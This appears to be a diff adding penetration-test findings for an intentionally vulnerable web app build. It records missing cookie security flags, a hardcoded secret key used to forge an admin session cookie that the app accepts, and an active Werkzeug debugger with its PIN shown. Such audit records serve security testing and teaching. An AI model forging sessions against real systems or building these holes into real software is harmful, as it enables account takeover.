@@ -1,0 +1,13 @@
+### Finding #05a: insecure session cookie flags (vulnerable build)
+  Set-Cookie: session=eyJyb2xlIjoiYWRtaW4iLCJ1c2VyIjoiYWRtaW4ifQ.axk_UA.bR6WNsZqruWVOe79P_rvzbVLEbA; Path=/
+  HttpOnly present: False  | SameSite present: False  | Secure present: False
+
+### Finding #05b: hardcoded SECRET_KEY -> session cookie forgery
+  Known secret from source: 'dev-secret-123'
+  forged session cookie: eyJ1c2VyIjoiYWRtaW4iLCJyb2xlIjoiYWRtaW4ifQ.axk_UA.EwdthMGNdR...
+  GET /dashboard with forged cookie -> HTTP 200
+  logged in as: admin
+
+### Finding #05c: Werkzeug debug mode active (interactive debugger)
+  * Debugger is active!
+  * Debugger PIN: 431-772-414
